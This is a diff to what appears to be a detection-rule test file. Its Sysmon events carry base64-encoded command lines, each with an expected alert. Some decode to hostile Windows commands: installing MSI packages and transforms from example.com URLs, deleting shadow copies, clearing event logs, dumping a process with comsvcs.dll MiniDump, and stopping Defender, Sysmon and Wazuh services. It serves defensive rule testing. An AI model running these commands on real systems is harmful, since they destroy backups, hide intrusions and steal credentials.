@@ -2733,6 +2733,1758 @@
    "note": "negative: the same tool five times from one parent is not a burst",
    "expect_level": 3,
    "repeat": 5
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900001}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvaSBDOlxUZW1wXGFnZW50Lm1zaSBTRVJWRVI9aHR0cHM6Ly9vY3MuZXhhbXBsZS5jb20vIC9xbg=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: local package, a property holds a URL"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900002}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJcbXNpZXhlYy5leGUiIC9pICJDOlxJbnN0YWxsXGFnZW50Lm1zaSIgL2wqdiBDOlxUZW1wXGEubG9nIFBBVENIU0VSVkVSPWh0dHBzOi8vcGF0Y2guZXhhbXBsZS5jb20vIE1ZVFJBTlNGT1JNUz1odHRwczovL2V4YW1wbGUuY29tL2EubXN0IC9xbg=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: property names that end in PATCH or TRANSFORMS words"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900003}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAveCB7M0YyNTA0RTAtNEY4OS0xMUQzLTlBMEMtMDMwNUU4MkMzMzAxfSBVUkw9Imh0dHBzOi8vZXhhbXBsZS5jb20vYnllIiAvcW4="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: removal by product code, a property holds a URL"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900004}",
+     "ProcessId": "4242",
+     "Image": "C:\\Users\\Public\\i.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "aS5leGUgL2kgQzpcVGVtcFxhZ2VudC5tc2kgU0VSVkVSPWh0dHBzOi8vb2NzLmV4YW1wbGUuY29tLyAvcW4="
+    }
+   },
+   "expect_rule": "906100",
+   "note": "near miss: renamed msiexec, local package, a property holds a URL (jt-portable-detect reports the program in Users\\Public)",
+   "expect_level": 6
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900005}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYy5leGUgL2kgImh0dHBzOi8vZXhhbXBsZS5jb20vYS5tc2kiIC9xbg=="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "quoted URL as the package",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900006}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAtcXVpZXQgLWkgaHR0cHM6Ly9leGFtcGxlLmNvbS9hLm1zaQ=="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "dash instead of slash",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900007}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvcW4gL3BhY2thZ2UgaHR0cHM6Ly9leGFtcGxlLmNvbS9hLm1zaSBTRVJWRVI9aHR0cHM6Ly9leGFtcGxlLmNvbS8="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "/package with a URL",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900008}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvaWh0dHBzOi8vZXhhbXBsZS5jb20vYS5tc2kgL3E="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "no space between option and URL",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900009}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvYSBodHRwczovL2V4YW1wbGUuY29tL2EubXNpIC9xbg=="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "administrative installation from a URL",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900010}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvam0gaHR0cHM6Ly9leGFtcGxlLmNvbS9hLm1zaQ=="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "advertised package from a URL",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900011}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvZmFtdXMgImh0dHBzOi8vZXhhbXBsZS5jb20vYS5tc2ki"
+    }
+   },
+   "expect_rule": "134051",
+   "note": "repair from a URL",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900012}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvaSBDOlxUZW1wXGFwcC5tc2kgVFJBTlNGT1JNUz1odHRwczovL2V4YW1wbGUuY29tL2EubXN0IC9xbg=="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "local package with a remote transform",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900013}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\msiexec.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bXNpZXhlYyAvaSBDOlxUZW1wXGFwcC5tc2kgUEFUQ0g9Imh0dHBzOi8vZXhhbXBsZS5jb20vYS5tc3AiIC9xbg=="
+    }
+   },
+   "expect_rule": "134051",
+   "note": "local package with a remote patch",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900014}",
+     "ProcessId": "4242",
+     "Image": "C:\\Users\\Public\\i.exe",
+     "OriginalFileName": "msiexec.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "aS5leGUgL2kgQzpcVGVtcFxhcHAubXNpIFRSQU5TRk9STVM9OmEubXN0O2h0dHBzOi8vZXhhbXBsZS5jb20vYi5tc3QgL3Fu"
+    }
+   },
+   "expect_rule": "134052",
+   "note": "renamed msiexec, remote transform in a list",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900015}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\Robocopy.exe",
+     "OriginalFileName": "robocopy.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cm9ib2NvcHkgRDpcc3JjXHNoYWRvd2NvcHkgRDpcb2xkXGRlbGV0ZSAvRQ=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: shadowcopy and delete are folder names"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900016}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+     "OriginalFileName": "wmic.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "d21pYyBzaGFkb3djb3B5IHdoZXJlICJJRD0nezBBMUIyQzNELTAwMDAtMDAwMC0wMDAwLTAwMDAwMDAwMDAwMX0nIiBkZWxldGU="
+    }
+   },
+   "expect_rule": "134003",
+   "note": "one shadow copy deleted with wmic",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900017}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+     "OriginalFileName": "wmic.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "d21pYyBwYXRoIFdpbjMyX1NoYWRvd0NvcHkgY2FsbCBkZWxldGU="
+    }
+   },
+   "expect_rule": "134003",
+   "note": "wmic path form",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900018}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "d2V2dHV0aWwgZXBsIFNlY3VyaXR5ICJDOlxsb2dzXG9sZCBjbCBjb3B5LmV2dHgi"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: export, \"cl\" is part of a file name"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900019}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "d2V2dHV0aWwgL3I6c3J2MSBjbGVhci1sb2cgU3lzdGVt"
+    }
+   },
+   "expect_rule": "134010",
+   "note": "option before the command",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900020}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "d2V2dHV0aWwuZXhlIHNsICJNaWNyb3NvZnQtV2luZG93cy1Qb3dlclNoZWxsL09wZXJhdGlvbmFsIiAvcTp0cnVlIC9lOmZhbHNl"
+    }
+   },
+   "expect_rule": "134010",
+   "note": "channel switched off",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900021}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtRmlsZSBDOlxzY3JpcHRzXGNsZWFyLWV2ZW50bG9nLnBzMSAtV2hhdElm"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a script named after the cmdlet"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900022}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtTm9Qcm9maWxlIC1Db21tYW5kICJDbGVhci1FdmVudExvZyAtTG9nTmFtZSBBcHBsaWNhdGlvbiI="
+    }
+   },
+   "expect_rule": "134012",
+   "note": "cmdlet run",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900023}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\Robocopy.exe",
+     "OriginalFileName": "robocopy.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cm9ib2NvcHkgQzpcc3JjIEQ6XHRvb2xzXG1pbmlkdW1wIGNvbXN2Y3MuZGxsIC9YRiBtaW5pZHVtcA=="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a file copy that names comsvcs.dll and minidump"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900024}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "RUNDLL32.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3NcU3lzdGVtMzJccnVuZGxsMzIuZXhlIiAiQzpcV2luZG93c1xTeXN0ZW0zMlxjb21zdmNzLmRsbCIgTWluaUR1bXAgNjEyIEM6XFRlbXBcYS5iaW4gZnVsbA=="
+    }
+   },
+   "expect_rule": "134015",
+   "note": "no comma, quoted DLL path",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900025}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Git\\cmd\\git.exe",
+     "OriginalFileName": "git.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "Z2l0IGNvbW1pdCAtbSAic3RvcCBldmVudGxvZyBub2lzZSI="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: words of a commit message"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900026}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Docker\\docker.exe",
+     "OriginalFileName": "docker.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "ZG9ja2VyIHN0b3Agc2Vuc2U="
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a container named sense"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900027}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtQ29tbWFuZCAiU3RvcC1TZXJ2aWNlIC1EaXNwbGF5TmFtZSAnTXkgZXZlbnRsb2cgZm9yd2FyZGVyJzsgR2V0LVNlcnZpY2UgZXZlbnRsb2ci"
+    }
+   },
+   "expect_rule": "none",
+   "note": "near miss: a display name that contains eventlog"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900028}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtQ29tbWFuZCAiU3RvcC1TZXJ2aWNlIC1Gb3JjZSAtTmFtZSBXaW5EZWZlbmQi"
+    }
+   },
+   "expect_rule": "134020",
+   "note": "options before the service name",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900029}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\net.exe",
+     "OriginalFileName": "net.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "bmV0IHN0b3AgV2luRGVmZW5kIC95"
+    }
+   },
+   "expect_rule": "134020",
+   "note": "net stop",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900030}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "c2MgXFxzcnYxIHN0b3AgU3lzbW9uNjQ="
+    }
+   },
+   "expect_rule": "134021",
+   "note": "sc against another host",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900031}",
+     "ProcessId": "4242",
+     "Image": "C:\\Users\\Public\\s.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0001-000000000001}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe"
+    },
+    "data_b64": {
+     "CommandLine": "cy5leGUgc3RvcCBXYXp1aFN2Yw=="
+    }
+   },
+   "expect_rule": "134021",
+   "note": "renamed sc",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-22 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000900032}",
+     "ProcessId": "4242",
